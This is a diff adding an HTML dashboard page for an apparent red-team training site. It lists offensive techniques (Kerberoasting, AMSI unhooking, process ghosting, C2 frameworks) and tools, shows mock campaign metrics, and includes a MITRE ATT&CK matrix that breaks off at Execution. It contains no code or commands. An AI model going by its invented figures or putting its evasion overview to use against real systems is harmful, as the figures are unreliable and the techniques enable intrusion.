@@ -1,0 +1,853 @@
+<!DOCTYPE html>
+
+<html class="dark" lang="en"><head><meta charset="utf-8"/><meta content="width=device-width, initial-scale=1.0" name="viewport"/><meta content="web_standard" name="shell-type"/><link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:opsz,wght,FILL,GRAD@20..48,100..700,0..1,-50..200" rel="stylesheet"/><link href="https://fonts.googleapis.com" rel="preconnect"/><link crossorigin="" href="https://fonts.gstatic.com" rel="preconnect"/><link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700;800&amp;family=Plus+Jakarta+Sans:wght@300;400;500;600;700&amp;family=Syne:wght@600;700;800&amp;display=swap" rel="stylesheet"/>
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/>
+<link href="https://fonts.googleapis.com/css2?family=Material+Symbols+Outlined:wght,FILL@100..700,0..1&amp;display=swap" rel="stylesheet"/><style>@layer base{html,body{margin:0;padding:0;}body{overscroll-behavior:none;}main>:first-child{margin-top:0!important;}main>:last-child{margin-bottom:0!important;}}::-webkit-scrollbar{display:none;}</style><script src="https://cdn.tailwindcss.com"></script><script id="tailwind-config">tailwind.config={darkMode:"class",theme:{extend:{colors:{"surface-variant":"#33353b","on-secondary-fixed":"#002110","on-primary-fixed":"#002022","outline-variant":"#3a494b","on-background":"#e2e2ea","tertiary-container":"#f1d1ff","tertiary-fixed-dim":"#e5b5ff","inverse-primary":"#00696f","inverse-surface":"#e2e2ea","on-primary":"#00373a","outline":"#849495","error":"#ffb4ab","secondary-fixed-dim":"#00e38b","surface-bright":"#37393f","primary-container":"#00f3ff","secondary":"#f5fff4","primary-fixed-dim":"#00dce6","surface-tint":"#00dce6","tertiary-fixed":"#f4d9ff","on-tertiary-fixed-variant":"#7000a8","secondary-fixed":"#56ffa8","secondary-container":"#16ff9e","background":"#111319","surface-container":"#1d2025","surface-container-low":"#191c21","primary":"#e3fdff","on-tertiary-container":"#9500df","on-error-container":"#ffdad6","primary-fixed":"#6ff6ff","on-surface-variant":"#b9cacb","surface-container-high":"#282a30","on-error":"#690005","surface-dim":"#111319","on-primary-container":"#006b71","surface":"#111319","on-surface":"#e2e2ea","surface-container-lowest":"#0c0e13","inverse-on-surface":"#2e3036","on-tertiary":"#4e0078","on-secondary-container":"#007243","on-primary-fixed-variant":"#004f53","surface-container-highest":"#33353b","on-tertiary-fixed":"#30004b","error-container":"#93000a","tertiary":"#fff6fd","on-secondary-fixed-variant":"#00522f","on-secondary":"#00391f"},borderRadius:{"DEFAULT":"0.125rem","lg":"0.25rem","xl":"0.5rem","full":"0.75rem"},spacing:{"gutter":"1.5rem","space-xs":"0.25rem","space-sm":"0.5rem","space-xl":"2.5rem","space-md":"1rem","gutter-mobile":"0.75rem","margin":"2rem","margin-mobile":"1rem","space-lg":"1.5rem"},fontFamily:{"headline-sm":["Syne"],"display-lg":["Syne"],"body-md":["Plus Jakarta Sans"],"body-sm":["Plus Jakarta Sans"],"body-lg":["Plus Jakarta Sans"],"label-lg":["JetBrains Mono"],"headline-xl":["Syne"],"headline-lg":["Syne"],"label-md":["JetBrains Mono"],"label-xs":["JetBrains Mono"],"headline-xl-mobile":["Syne"],"headline-lg-mobile":["Syne"],"code-md":["JetBrains Mono"],"display-lg-mobile":["Syne"]},fontSize:{"headline-sm":["20px",{"lineHeight":"28px","letterSpacing":"0em","fontWeight":"600"}],"display-lg":["56px",{"lineHeight":"64px","letterSpacing":"-0.03em","fontWeight":"800"}],"body-md":["15px",{"lineHeight":"24px","fontWeight":"400"}],"body-sm":["13px",{"lineHeight":"20px","fontWeight":"400"}],"body-lg":["18px",{"lineHeight":"28px","fontWeight":"400"}],"label-lg":["13px",{"lineHeight":"18px","letterSpacing":"0.06em","fontWeight":"600"}],"headline-xl":["40px",{"lineHeight":"48px","letterSpacing":"-0.02em","fontWeight":"700"}],"headline-lg":["32px",{"lineHeight":"40px","letterSpacing":"-0.01em","fontWeight":"700"}],"label-md":["11px",{"lineHeight":"16px","letterSpacing":"0.08em","fontWeight":"600"}],"label-xs":["9px",{"lineHeight":"12px","letterSpacing":"0.12em","fontWeight":"700"}],"headline-xl-mobile":["28px",{"lineHeight":"36px","letterSpacing":"-0.01em","fontWeight":"700"}],"headline-lg-mobile":["24px",{"lineHeight":"32px","letterSpacing":"0em","fontWeight":"700"}],"code-md":["14px",{"lineHeight":"22px","fontWeight":"500"}],"display-lg-mobile":["36px",{"lineHeight":"44px","letterSpacing":"-0.02em","fontWeight":"800"}]}}}}</script></head><body class="bg-surface font-body-md text-on-surface antialiased selection:bg-primary-container selection:text-on-primary"><header class="fixed top-0 w-full z-50 bg-surface-container-lowest/80 backdrop-blur-xl shadow-[0_4px_30px_rgba(0,0,0,0.6)]"><div class="h-20 w-full px-margin flex items-center justify-between gap-space-md"><div class="flex items-center gap-space-md shrink-0"><img alt="Kataksh Cybertech Logo" class="h-8 w-auto object-contain" src="https://lh3.googleusercontent.com/aida/ALJJyrAIujkfMaRoOc2KoSBYQpWXqZPS_98z-JHu9swoARU8v6kP-t9i01TowiJCJu_HBnlj-U2JEFwynazBgr-9cQL8-E9zI1MkvwjJPj6Mohgb31ECTaGJ-tvJnNhlA7qVYSJ3Ol2FuWXBtFNhz0qj9Ms0yXQnHagk1x5sBxJuxjy1HE3PvRScp8Ck9jUTk6CJ2RLZM2O1tbMrA4Qz-4Fx4CkYgozMwqp3FE_ZrK-uCc3E"/><div class="flex flex-col"><div class="flex items-center gap-space-xs"><span class="font-headline-sm text-headline-sm tracking-wider text-primary font-bold">KATAKSH</span><span class="font-headline-sm text-headline-sm text-outline-variant font-light">//</span><span class="font-headline-sm text-headline-sm tracking-wider text-on-surface font-semibold">CYBERTECH</span></div><div class="flex items-center gap-space-xs mt-0.5"><span class="flex h-2 w-2 relative"><span class="animate-ping absolute inline-flex h-full w-full rounded-full bg-secondary-container opacity-75"></span><span class="relative inline-flex rounded-full h-2 w-2 bg-secondary-container"></span></span><span class="font-label-xs text-label-xs uppercase px-1.5 py-0.5 rounded bg-surface-container-high text-secondary-fixed tracking-widest">SYS.ONLINE v4.2</span></div></div></div><nav class="hidden 2xl:flex items-center gap-space-xs p-1 rounded-xl bg-surface-container-low" data-active-classes="text-primary-container bg-surface-container-high font-semibold shadow-[0_0_12px_rgba(0,243,255,0.2)]"><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="cybersecurity-hub" href="#">Hub</a><a aria-current="page" class="px-space-sm py-space-xs rounded-lg uppercase tracking-wider transition-all whitespace-nowrap text-primary-container bg-surface-container-high font-semibold shadow-[0_0_12px_rgba(0,243,255,0.2)]" data-path="red-team" href="#">Red Team</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="blue-team" href="#">Blue Team &amp; SOC</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="dfir" href="#">DFIR &amp; Labs</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="grc" href="#">GRC Matrix</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="mind-map" href="#">Role Mind-Map</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="resource-vault" href="#">Vault</a><a class="px-space-sm py-space-xs rounded-lg font-label-md text-label-md uppercase tracking-wider text-on-surface-variant hover:text-on-surface hover:bg-surface-container transition-all whitespace-nowrap" data-path="cyber-range" href="#">Cyber Range</a></nav><div class="flex items-center gap-space-md shrink-0"><div class="hidden md:flex items-center gap-space-xs px-space-sm py-1 rounded bg-surface-container-high text-on-surface-variant font-code-md text-code-md cursor-pointer hover:text-primary transition-colors"><span class="font-label-xs text-label-xs text-outline">CMD</span><span class="font-code-md text-code-md tracking-tight">[ Ctrl + K ]</span></div><div class="hidden sm:flex items-center gap-space-xs px-space-md py-1.5 rounded-full bg-error-container/20 shadow-[0_0_15px_rgba(255,180,171,0.25)]"><span class="h-2 w-2 rounded-full bg-error animate-pulse"></span><span class="font-label-xs text-label-xs tracking-wider uppercase text-error">Threat Level: ELEVATED</span></div><a class="px-space-md py-2 rounded-lg bg-primary-container text-on-primary-container font-label-md text-label-md uppercase tracking-wider font-bold shadow-[0_0_16px_rgba(0,243,255,0.4)] hover:shadow-[0_0_24px_rgba(0,243,255,0.7)] hover:bg-primary transition-all duration-200 flex items-center gap-space-xs" data-path="cyber-range" href="#"><span class="material-symbols-outlined text-[16px]">terminal</span><span>Access Terminal</span></a><div class="w-8 h-8 rounded-full bg-primary flex items-center justify-center shrink-0"><span class="material-symbols-outlined text-on-primary text-[18px]">person</span></div></div></div></header><main class="w-full pt-20 bg-surface min-h-screen"><div class="flex flex-col w-full">
+<!-- Sub-Header Tactical Telemetry HUD -->
+<section class="relative w-full bg-surface-container-lowest px-margin py-space-md shadow-2xl overflow-hidden">
+<div class="absolute inset-0 bg-[radial-gradient(ellipse_at_top_right,_var(--tw-gradient-stops))] from-error-container/10 via-transparent to-transparent pointer-events-none"></div>
+<div class="relative z-10 flex flex-col lg:flex-row lg:items-center lg:justify-between gap-space-md">
+<!-- Title & Mission Profile -->
+<div class="flex flex-col gap-1">
+<div class="flex items-center gap-space-xs">
+<span class="px-2 py-0.5 rounded font-label-xs text-label-xs uppercase bg-error-container/30 text-error font-bold tracking-widest flex items-center gap-1">
+<span class="w-1.5 h-1.5 rounded-full bg-error animate-ping"></span>
+            OP_VECTOR: RED_ALPHA
+          </span>
+<span class="font-code-md text-code-md text-outline-variant">|</span>
+<span class="font-label-xs text-label-xs uppercase text-on-surface-variant tracking-wider">SEC_CLEARANCE: LEVEL-4 TACTICAL</span>
+</div>
+<h1 class="font-headline-xl text-headline-xl text-primary font-extrabold tracking-tight flex items-center gap-space-xs">
+          ADVERSARY EMULATION &amp; OFFENSIVE LABS
+          <span class="text-error font-mono text-headline-sm font-semibold">///</span>
+</h1>
+<p class="font-body-sm text-body-sm text-on-surface-variant max-w-2xl">
+          Continuous full-scope offensive tradecraft simulation, Active Directory privilege escalation pipelines, zero-day weaponization, and evasive C2 mesh orchestration.
+        </p>
+</div>
+<!-- Quick Metrics Ribbon -->
+<div class="grid grid-cols-2 sm:grid-cols-4 gap-space-sm">
+<div class="p-space-sm rounded-lg bg-surface-container-low flex flex-col">
+<span class="font-label-xs text-label-xs text-outline">ACTIVE C2 BEACONS</span>
+<div class="flex items-baseline gap-space-xs mt-0.5">
+<span class="font-label-lg text-label-lg font-bold text-secondary-fixed">14 MESH</span>
+<span class="font-label-xs text-label-xs text-secondary-fixed-dim">SLIVER/MYTHIC</span>
+</div>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-low flex flex-col">
+<span class="font-label-xs text-label-xs text-outline">TARGET OBJECTIVE</span>
+<div class="flex items-baseline gap-space-xs mt-0.5">
+<span class="font-label-lg text-label-lg font-bold text-error">DOMAIN CONTROLLER</span>
+<span class="font-label-xs text-label-xs text-outline">DA SYN</span>
+</div>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-low flex flex-col">
+<span class="font-label-xs text-label-xs text-outline">EVASION POSTURE</span>
+<div class="flex items-baseline gap-space-xs mt-0.5">
+<span class="font-label-lg text-label-lg font-bold text-primary-fixed">EDR BYPASS: 98%</span>
+<span class="font-label-xs text-label-xs text-primary-container">AMSI-KILL</span>
+</div>
+</div>
+<div class="p-space-sm rounded-lg bg-surface-container-low flex flex-col">
+<span class="font-label-xs text-label-xs text-outline">EXFILTRATION TUNNEL</span>
+<div class="flex items-baseline gap-space-xs mt-0.5">
+<span class="font-label-lg text-label-lg font-bold text-tertiary-fixed">DNS STAGING</span>
+<span class="font-label-xs text-label-xs text-on-tertiary-fixed-variant">8.4 MB/s</span>
+</div>
+</div>
+</div>
+</div>
+<!-- Interactive Tactical Kill Chain Progression Line -->
+<div class="mt-space-md pt-space-sm bg-surface-container/60 rounded-xl p-space-md">
+<div class="flex items-center justify-between mb-space-xs">
+<span class="font-label-xs text-label-xs uppercase tracking-wider text-primary flex items-center gap-1.5">
+<span class="material-symbols-outlined text-[15px]">timeline</span>
+          Current Kill Chain Trajectory // Campaign: Obsidian Phantom
+        </span>
+<span class="font-code-md text-code-md text-error font-bold">STAGE 06 / 08: LATERAL MOVEMENT</span>
+</div>
+<div class="grid grid-cols-2 md:grid-cols-4 lg:grid-cols-8 gap-1.5 text-center">
+<div class="p-1.5 rounded bg-surface-container-highest text-secondary-fixed">
+<span class="font-label-xs text-label-xs block text-outline">01. RECON</span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed">PASSED (100%)</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container-highest text-secondary-fixed">
+<span class="font-label-xs text-label-xs block text-outline">02. WEAPONIZE</span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed">COMPILED</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container-highest text-secondary-fixed">
+<span class="font-label-xs text-label-xs block text-outline">03. DELIVERY</span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed">SPEARPHISH OK</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container-highest text-secondary-fixed">
+<span class="font-label-xs text-label-xs block text-outline">04. EXPLOITATION</span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed">CVE-2024-38077</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container-highest text-secondary-fixed">
+<span class="font-label-xs text-label-xs block text-outline">05. PRIV ESC</span>
+<span class="font-label-xs text-label-xs font-bold text-secondary-fixed">SYSTEM LVL</span>
+</div>
+<div class="p-1.5 rounded bg-error-container/40 text-error shadow-[0_0_12px_rgba(255,180,171,0.25)] animate-pulse">
+<span class="font-label-xs text-label-xs block text-error-container">06. LATERAL</span>
+<span class="font-label-xs text-label-xs font-bold text-error">IN PROGRESS</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container text-outline">
+<span class="font-label-xs text-label-xs block text-outline-variant">07. STAGING</span>
+<span class="font-label-xs text-label-xs font-bold text-outline">PENDING</span>
+</div>
+<div class="p-1.5 rounded bg-surface-container text-outline">
+<span class="font-label-xs text-label-xs block text-outline-variant">08. EXFIL</span>
+<span class="font-label-xs text-label-xs font-bold text-outline">LOCKED</span>
+</div>
+</div>
+</div>
+</section>
+<!-- Deep Sub-Domains Vector Matrix -->
+<section class="w-full px-margin py-space-xl flex flex-col gap-space-lg">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-sm">
+<div class="flex flex-col gap-1">
+<span class="font-label-xs text-label-xs uppercase tracking-widest text-primary font-bold">CORE TACTICAL VECTORS</span>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold tracking-tight">Specialized Offensive Domains</h2>
+</div>
+<div class="flex items-center gap-space-xs font-label-xs text-label-xs text-outline">
+<span class="w-2 h-2 rounded-full bg-secondary-fixed inline-block"></span> 5 Active Operational Sub-Sectors
+      </div>
+</div>
+<!-- Asymmetrical Grid of Vector Cards -->
+<div class="grid grid-cols-1 md:grid-cols-2 lg:grid-cols-3 gap-space-md">
+<!-- Domain 1: Physical & OSINT -->
+<div class="group rounded-xl bg-surface-container-low p-space-md hover:bg-surface-container transition-all flex flex-col justify-between shadow-lg relative overflow-hidden">
+<div class="absolute top-0 right-0 w-24 h-24 bg-gradient-to-bl from-primary-container/10 to-transparent pointer-events-none rounded-bl-full"></div>
+<div class="flex flex-col gap-space-sm relative z-10">
+<div class="flex items-center justify-between">
+<span class="p-2 rounded bg-surface-container-highest text-primary-container">
+<span class="material-symbols-outlined text-[20px]">badge</span>
+</span>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-surface-container-highest text-outline">SUB-VEC // 01</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Physical Security &amp; Social Engineering</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Kinetic penetration testing, physical security controls auditing, RFID/Prox badge cloning, covert drop-boxes, and tailored cognitive human-engineering vectors.
+          </p>
+<div class="p-space-xs rounded bg-surface-container-lowest/80 font-code-md text-code-md text-outline">
+<span class="text-primary-fixed">Tools:</span> Proxmark3 Rdv4, Flipper Zero, Wi-Fi Pineapple, Hak5 Rubber Ducky, Recon-ng, Maltego OSINT graphs.
+          </div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between">
+<span class="font-label-xs text-label-xs text-secondary-fixed">AUDIT STATUS: FULL HARVEST</span>
+<button class="px-space-sm py-1 rounded bg-surface-container-high hover:bg-primary-container hover:text-on-primary font-label-xs text-label-xs uppercase text-on-surface transition-all flex items-center gap-1">
+<span>Explore Vector</span>
+<span class="material-symbols-outlined text-[14px]">arrow_forward</span>
+</button>
+</div>
+</div>
+<!-- Domain 2: Web App & API Pentest -->
+<div class="group rounded-xl bg-surface-container-low p-space-md hover:bg-surface-container transition-all flex flex-col justify-between shadow-lg relative overflow-hidden">
+<div class="absolute top-0 right-0 w-24 h-24 bg-gradient-to-bl from-error-container/15 to-transparent pointer-events-none rounded-bl-full"></div>
+<div class="flex flex-col gap-space-sm relative z-10">
+<div class="flex items-center justify-between">
+<span class="p-2 rounded bg-surface-container-highest text-error">
+<span class="material-symbols-outlined text-[20px]">webhook</span>
+</span>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-surface-container-highest text-outline">SUB-VEC // 02</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Web Applications &amp; Modern APIs</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Zero-knowledge modern web audits, blind SSRF exploitation, GraphQL schema ingestion vulnerabilities, JWT signature forgery, and complex asynchronous race conditions.
+          </p>
+<div class="p-space-xs rounded bg-surface-container-lowest/80 font-code-md text-code-md text-outline">
+<span class="text-primary-fixed">Focus:</span> Burp Suite Professional, Caido, Turbo Intruder, AuthMatrix, Postman, custom HTTP smuggling runners.
+          </div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between">
+<span class="font-label-xs text-label-xs text-error font-bold">CRITICAL EXPLOITS: ACTIVE</span>
+<button class="px-space-sm py-1 rounded bg-surface-container-high hover:bg-primary-container hover:text-on-primary font-label-xs text-label-xs uppercase text-on-surface transition-all flex items-center gap-1">
+<span>Explore Vector</span>
+<span class="material-symbols-outlined text-[14px]">arrow_forward</span>
+</button>
+</div>
+</div>
+<!-- Domain 3: Active Directory & Internal Network -->
+<div class="group rounded-xl bg-surface-container-low p-space-md hover:bg-surface-container transition-all flex flex-col justify-between shadow-lg relative overflow-hidden">
+<div class="absolute top-0 right-0 w-24 h-24 bg-gradient-to-bl from-primary/10 to-transparent pointer-events-none rounded-bl-full"></div>
+<div class="flex flex-col gap-space-sm relative z-10">
+<div class="flex items-center justify-between">
+<span class="p-2 rounded bg-surface-container-highest text-primary-fixed">
+<span class="material-symbols-outlined text-[20px]">account_tree</span>
+</span>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-surface-container-highest text-outline">SUB-VEC // 03</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Active Directory &amp; Lateral Movement</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            Full forest domain dominance pipelines: Kerberoasting, AS-REP roasting, Unconstrained Delegation abuse, ADCS certificate templating flaws, and BloodHound graph shortest-path DA analysis.
+          </p>
+<div class="p-space-xs rounded bg-surface-container-lowest/80 font-code-md text-code-md text-outline">
+<span class="text-primary-fixed">Arsenal:</span> BloodHound CE, Certipy, Mimikatz, Rubeus, Impacket, Responder, CrackMapExec / NetExec.
+          </div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between">
+<span class="font-label-xs text-label-xs text-secondary-fixed">TIER 0 TARGETING: READY</span>
+<button class="px-space-sm py-1 rounded bg-surface-container-high hover:bg-primary-container hover:text-on-primary font-label-xs text-label-xs uppercase text-on-surface transition-all flex items-center gap-1">
+<span>Explore Vector</span>
+<span class="material-symbols-outlined text-[14px]">arrow_forward</span>
+</button>
+</div>
+</div>
+<!-- Domain 4: Cloud & Container Weaponization -->
+<div class="group rounded-xl bg-surface-container-low p-space-md hover:bg-surface-container transition-all flex flex-col justify-between shadow-lg relative overflow-hidden">
+<div class="absolute top-0 right-0 w-24 h-24 bg-gradient-to-bl from-tertiary-container/15 to-transparent pointer-events-none rounded-bl-full"></div>
+<div class="flex flex-col gap-space-sm relative z-10">
+<div class="flex items-center justify-between">
+<span class="p-2 rounded bg-surface-container-highest text-tertiary-fixed">
+<span class="material-symbols-outlined text-[20px]">cloud_sync</span>
+</span>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-surface-container-highest text-outline">SUB-VEC // 04</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Cloud &amp; Container Weaponization</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+            AWS/GCP/Azure IAM policy role escalation, cross-tenant lateral traversal, Kubernetes API server hijacking, misconfigured container runtime escapes (cgroups/nsenter), and IMDSv2 pivots.
+          </p>
+<div class="p-space-xs rounded bg-surface-container-lowest/80 font-code-md text-code-md text-outline">
+<span class="text-primary-fixed">Tech:</span> Pacu, ScoutSuite, Peirates, CDK, Deepce, Kube-hunter, TruffleHog secrets scanner.
+          </div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between">
+<span class="font-label-xs text-label-xs text-primary-fixed">K8S ESCAPES: DOCUMENTED</span>
+<button class="px-space-sm py-1 rounded bg-surface-container-high hover:bg-primary-container hover:text-on-primary font-label-xs text-label-xs uppercase text-on-surface transition-all flex items-center gap-1">
+<span>Explore Vector</span>
+<span class="material-symbols-outlined text-[14px]">arrow_forward</span>
+</button>
+</div>
+</div>
+<!-- Domain 5: Shellcode, Evasion & C2 (Span 2 cols on lg) -->
+<div class="lg:col-span-2 group rounded-xl bg-surface-container-low p-space-md hover:bg-surface-container transition-all flex flex-col justify-between shadow-lg relative overflow-hidden">
+<div class="absolute top-0 right-0 w-48 h-48 bg-gradient-to-bl from-error-container/20 to-transparent pointer-events-none rounded-bl-full"></div>
+<div class="flex flex-col gap-space-sm relative z-10">
+<div class="flex items-center justify-between">
+<div class="flex items-center gap-space-xs">
+<span class="p-2 rounded bg-surface-container-highest text-error">
+<span class="material-symbols-outlined text-[20px]">terminal</span>
+</span>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-error-container/20 text-error font-bold">ELITE SPECIALIZATION</span>
+</div>
+<span class="font-label-xs text-label-xs uppercase px-2 py-0.5 rounded bg-surface-container-highest text-outline">SUB-VEC // 05</span>
+</div>
+<h3 class="font-headline-sm text-headline-sm text-primary font-bold">Custom Shellcode, EDR Evasion &amp; C2 Architecture</h3>
+<p class="font-body-sm text-body-sm text-on-surface-variant max-w-3xl">
+            Low-level offensive engineering in C/C++/Rust: direct and indirect syscall stubs, dynamic module stomping, AMSI and ETW unhooking, sleeping beacon obfuscation (Ekko/Krona timers), and distributed egress redirectors via Cloudflare Workers and Fastly CDNs.
+          </p>
+<div class="grid grid-cols-1 sm:grid-cols-2 gap-space-sm mt-space-xs">
+<div class="p-space-xs rounded bg-surface-container-lowest font-code-md text-code-md text-outline">
+<span class="text-error font-bold">Evasion Techniques:</span>
+<ul class="list-disc list-inside text-body-sm text-on-surface-variant mt-1">
+<li>Hardware Breakpoint API Hook Bypass</li>
+<li>Fibers execution &amp; Early Cascade Injection</li>
+<li>Process Hollowing / Ghosting / Herpaderping</li>
+</ul>
+</div>
+<div class="p-space-xs rounded bg-surface-container-lowest font-code-md text-code-md text-outline">
+<span class="text-secondary-fixed font-bold">C2 Framework Orchestration:</span>
+<ul class="list-disc list-inside text-body-sm text-on-surface-variant mt-1">
+<li>Mythic C2 with custom Apollo/Athena agents</li>
+<li>Cobalt Strike with tailored Malleable C2 Profiles</li>
+<li>Sliver mTLS &amp; WireGuard stagers</li>
+</ul>
+</div>
+</div>
+</div>
+<div class="mt-space-md pt-space-sm flex items-center justify-between">
+<span class="font-label-xs text-label-xs text-secondary-fixed font-semibold">ARSENAL INTEGRITY: 100% STEALTH COMPLIANT</span>
+<button class="px-space-md py-1.5 rounded bg-primary-container text-on-primary-container font-label-xs text-label-xs uppercase font-bold shadow-[0_0_12px_rgba(0,243,255,0.3)] hover:shadow-[0_0_18px_rgba(0,243,255,0.6)] transition-all">
+            Open Weaponization Lab
+          </button>
+</div>
+</div>
+</div>
+</section>
+<!-- Interactive MITRE ATT&CK Enterprise Matrix Navigator -->
+<section class="w-full px-margin py-space-xl bg-surface-container-lowest flex flex-col gap-space-md shadow-2xl">
+<div class="flex flex-col md:flex-row md:items-end justify-between gap-space-sm">
+<div class="flex flex-col gap-1">
+<span class="font-label-xs text-label-xs uppercase tracking-widest text-primary font-bold">TACTICAL BEHAVIOR MATRIX</span>
+<h2 class="font-headline-lg text-headline-lg text-on-surface font-bold tracking-tight">MITRE ATT&amp;CK® Enterprise Navigator</h2>
+<p class="font-body-sm text-body-sm text-on-surface-variant">
+          Adversary TTP taxonomy for red teams. Select a tactic column to explore active weaponized techniques.
+        </p>
+</div>
+<div class="flex items-center gap-space-xs">
+<button class="px-space-sm py-1.5 rounded bg-surface-container-high hover:bg-surface-container-highest text-on-surface font-label-xs text-label-xs uppercase transition-colors" id="mitre-expand-all">
+          Reset Matrix
+        </button>
+<span class="px-2 py-1 rounded bg-error-container/30 text-error font-label-xs text-label-xs uppercase font-bold">Coverage: 74% Emulated</span>
+</div>
+</div>
+<!-- Scrollable Horizontal Grid of Tactics -->
+<div class="w-full overflow-x-auto pb-space-sm">
+<div class="min-w-[1200px] grid grid-cols-11 gap-2">
+<!-- Tactic 1: Recon -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Recon</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0043</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1595 Active Scanning
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1592 Gather Host Info
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1589 Gather Ident
+            </div>
+</div>
+</div>
+<!-- Tactic 2: Resource Dev -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Resource Dev</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0042</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1583 Acquire Infra
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1587 Develop Cap
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1588 Obtain Cap
+            </div>
+</div>
+</div>
+<!-- Tactic 3: Initial Access -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-error-container/30 text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-error block truncate">Init Access</span>
+<span class="font-code-md text-code-md text-error block text-[10px]">TA0001</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1566 Spearphish
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1190 Exploit Public
+            </div>
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface text-[11px] leading-tight hover:bg-surface-container-highest hover:text-error cursor-pointer transition-colors">
+              T1078 Valid Accounts
+            </div>
+</div>
+</div>
+<!-- Tactic 4: Execution -->
+<div class="flex flex-col gap-1.5 bg-surface-container-low p-2 rounded-lg">
+<div class="p-1 rounded bg-surface-container-high text-center">
+<span class="font-label-xs text-label-xs uppercase font-bold text-primary block truncate">Execution</span>
+<span class="font-code-md text-code-md text-outline block text-[10px]">TA0002</span>
+</div>
+<div class="flex flex-col gap-1">
+<div class="p-1.5 rounded bg-surface-container text-body-sm text-on-surface-variant text-[11px] leading-tight hover:bg-surface-container-highest hover:text-primary cursor-pointer transition-colors">
+              T1059 Command Int
+            </div>
